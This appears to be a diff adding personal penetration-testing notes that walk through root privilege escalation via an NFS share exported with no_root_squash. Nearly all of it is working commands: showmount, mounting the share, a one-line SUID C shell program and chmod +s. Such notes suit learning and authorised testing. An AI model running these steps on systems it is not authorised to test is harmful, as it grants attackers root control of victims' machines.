@@ -1,0 +1,21 @@
+NFS root squashing 
+
+check "cat /etc/exports" we can see a folder name and "no_root_squash"
+
+no_root_squash :- This means we can mount this folder and can share it. Any thing we store it in the folder, they will run as root. 
+
+
+
+
+1) From the Kali 
+	showmount -e <Target IP>
+2) Make new directory to mount
+	mkdir /tmp/mount
+	mount -o rw,vers=2 <Target IP>:/<Folder which can be mounted> <Path where we want to mount /tmp/mount>
+3) Create a one liner c code to have priv escalation. 
+	echo 'int main() { setgid(0); setuid(0); system("/bin/bash"); return 0;}' > /tmp/mount/priv.c
+4) Compile the c code 
+	gcc <Path of source file> -o <Path of output file to be saved to>
+5) Change the permission 
+	chmod +s /tmp/mount/priv
+6) Now we can move to the victim and we can run the script priv. 
